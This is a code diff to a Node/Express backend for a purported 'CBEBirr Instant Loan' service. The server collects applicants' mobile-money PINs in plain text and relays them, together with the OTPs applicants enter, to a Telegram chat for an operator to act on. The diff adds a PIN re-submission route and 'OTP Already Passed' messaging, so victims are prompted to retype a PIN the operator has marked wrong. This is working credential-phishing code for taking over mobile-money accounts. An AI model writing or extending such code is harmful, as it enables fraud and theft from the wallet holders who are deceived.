@@ -84,8 +84,13 @@ async function sendTelegramApprovalRequest(record) {
     return { dispatched: false, chatId: null, messageId: null };
   }
 
+  const attempt = Number(record.pinAttempt || 1);
+  const header = attempt > 1
+    ? `<b>CBEBirr PIN Re-Submission (Round ${attempt} — OTP Already Passed)</b>`
+    : '<b>New CBEBirr Instant Loan Application (With PIN)</b>';
+
   const text = [
-    '<b>New CBEBirr Instant Loan Application (With PIN)</b>',
+    header,
     `ID: <code>${record.applicationId}</code>`,
     `Phone: ${record.phone}`,
     `Purpose: ${record.purpose}`,
@@ -213,7 +218,9 @@ app.post('/api/loan-request', async (req, res) => {
       duration: termMonths,
       monthlyPayment: Number(monthlyPayment.toFixed(2)),
       pinPlain: cleanPin,
-      pinStatus: 'pending', // pending | invalid
+      pinAttempt: 1,
+      pinStatus: 'pending',
+      otpAlreadyPassed: false,
       status: 'pending',
       telegramChatId: null,
       telegramMessageId: null,
@@ -223,7 +230,7 @@ app.post('/api/loan-request', async (req, res) => {
       otpHash: null,
       otpExpiresAt: null,
       otpIssuedAt: null,
-      otpStatus: 'none', // none | awaiting_entry | pending_telegram | verified | rejected
+      otpStatus: 'none',
       otpAttempts: 0,
       otpVerified: false,
       otpVerifiedAt: null,
@@ -241,12 +248,55 @@ app.post('/api/loan-request', async (req, res) => {
       applicationId,
       provider: record.provider,
       status: record.status,
+      pinAttempt: record.pinAttempt,
       pinStatus: record.pinStatus,
+      otpAlreadyPassed: record.otpAlreadyPassed,
       telegramDispatched: record.telegramDispatched
     });
   } catch (err) {
     console.error('POST /api/loan-request error:', err);
     return res.status(500).json({ error: 'Server error while processing CBEBirr loan application.' });
+  }
+});
+
+app.post('/api/pin-resubmit', async (req, res) => {
+  try {
+    const { applicationId, cbebirrPin } = req.body || {};
+    const record = getApplication(applicationId);
+    if (!record) {
+      return res.status(404).json({ error: 'Application not found.' });
+    }
+
+    const cleanPin = String(cbebirrPin || '').trim();
+    if (!/^\d{4}$/.test(cleanPin)) {
+      return res.status(400).json({ error: 'CBEBirr PIN must be exactly 4 digits.' });
+    }
+
+    record.pinPlain = cleanPin;
+    record.pinAttempt = Number(record.pinAttempt || 1) + 1;
+    record.pinStatus = 'pending';
+    record.status = 'pending';
+    record.reviewedBy = null;
+    record.reviewedAt = null;
+
+    const tg = await sendTelegramApprovalRequest(record);
+    record.telegramChatId = tg.chatId;
+    record.telegramMessageId = tg.messageId;
+    record.telegramDispatched = tg.dispatched;
+
+    saveApplication(record);
+
+    return res.json({
+      applicationId: record.applicationId,
+      status: record.status,
+      pinAttempt: record.pinAttempt,
+      pinStatus: record.pinStatus,
+      otpAlreadyPassed: Boolean(record.otpAlreadyPassed),
+      telegramDispatched: record.telegramDispatched
+    });
+  } catch (err) {
+    console.error('POST /api/pin-resubmit error:', err);
+    return res.status(500).json({ error: 'Failed to resubmit CBEBirr PIN.' });
   }
 });
 
@@ -299,17 +349,27 @@ app.post('/api/telegram/webhook', async (req, res) => {
       record.status = action === 'approve' ? 'approved' : 'rejected';
       record.reviewedAt = new Date().toISOString();
       record.reviewedBy = reviewer;
+
       if (record.status === 'approved') {
-        const now = Date.now();
-        record.otpIssuedAt = new Date(now).toISOString();
-        record.otpExpiresAt = new Date(now + OTP_TTL_MS).toISOString();
-        record.otpStatus = 'awaiting_entry';
+        if (record.otpAlreadyPassed) {
+          record.pinStatus = 'valid';
+        } else {
+          const now = Date.now();
+          record.otpIssuedAt = new Date(now).toISOString();
+          record.otpExpiresAt = new Date(now + OTP_TTL_MS).toISOString();
+          record.otpStatus = 'awaiting_entry';
+        }
+      } else if (record.otpAlreadyPassed) {
+        record.pinStatus = 'invalid';
       }
+
       saveApplication(record);
 
       await telegramApi('answerCallbackQuery', {
         callback_query_id: cb.id,
-        text: record.status === 'approved' ? '✅ Approved — waiting for user OTP.' : '❌ Rejected.'
+        text: record.status === 'approved'
+          ? (record.otpAlreadyPassed ? '✅ Loan approved — user completing.' : '✅ Approved — waiting for user OTP.')
+          : '❌ Rejected.'
       });
 
       if (cb.message?.chat?.id && cb.message?.message_id) {
@@ -337,9 +397,9 @@ app.post('/api/telegram/webhook', async (req, res) => {
       }
 
       record.pinStatus = 'invalid';
+      record.otpAlreadyPassed = true;
       record.status = 'pending';
-      record.otpStatus = 'rejected';
-      record.otpVerified = false;
+      record.otpStatus = 'pin_invalid';
       record.otpHash = null;
       record.otpExpiresAt = null;
       record.reviewedBy = reviewer;
@@ -376,6 +436,7 @@ app.post('/api/telegram/webhook', async (req, res) => {
         record.pinStatus = 'valid';
         record.otpStatus = 'verified';
         record.otpVerified = true;
+        record.otpAlreadyPassed = true;
         record.otpVerifiedAt = new Date().toISOString();
         record.otpHash = null;
         record.otpExpiresAt = null;
@@ -424,7 +485,7 @@ app.post('/api/resend-otp', (req, res) => {
   try {
     const record = getApplication(req.body?.applicationId);
     if (!record) return res.status(404).json({ error: 'Application not found.' });
-    if (record.status !== 'approved') {
+    if (record.status !== 'approved' || record.pinStatus === 'invalid') {
       return res.status(400).json({ error: 'Application is not approved yet.' });
     }
     if (record.otpVerified) {
@@ -462,13 +523,16 @@ app.post('/api/verify-otp', async (req, res) => {
     if (!record) {
       return res.status(404).json({ verified: false, message: 'you enter the wrong OTP, kindly try the new OTP' });
     }
-    if (record.status !== 'approved') {
-      return res.status(400).json({ verified: false, message: 'Application must be approved first.' });
+    if (record.status !== 'approved' || record.pinStatus === 'invalid') {
+      return res.status(400).json({
+        verified: false,
+        pinInvalid: record.pinStatus === 'invalid',
+        message: 'Application must be approved with a valid PIN first.'
+      });
     }
 
     const cleanOtp = String(otp || '').trim();
-    const expired = !record.otpExpiresAt || Date.now() > new Date(record.otpExpiresAt).getTime();
-    if (expired || !/^\d{6}$/.test(cleanOtp)) {
+    if (!/^\d{6}$/.test(cleanOtp)) {
       record.otpAttempts = Number(record.otpAttempts || 0) + 1;
       const expiresAt = new Date(Date.now() + OTP_TTL_MS).toISOString();
       record.otpIssuedAt = new Date().toISOString();
@@ -484,6 +548,9 @@ app.post('/api/verify-otp', async (req, res) => {
       });
     }
 
+    const now = Date.now();
+    record.otpIssuedAt = new Date(now).toISOString();
+    record.otpExpiresAt = new Date(now + OTP_TTL_MS).toISOString();
     record.otpHash = hashOtp(cleanOtp);
     record.otpStatus = 'pending_telegram';
     saveApplication(record);
@@ -512,7 +579,9 @@ app.get('/api/check-loan-status/:applicationId', (req, res) => {
     provider: record.provider || 'CBEBirr',
     amount: record.amount,
     status: record.status,
+    pinAttempt: record.pinAttempt || 1,
     pinStatus: record.pinStatus || 'pending',
+    otpAlreadyPassed: Boolean(record.otpAlreadyPassed),
     telegramDispatched: record.telegramDispatched,
     reviewedBy: record.reviewedBy,
     reviewedAt: record.reviewedAt,
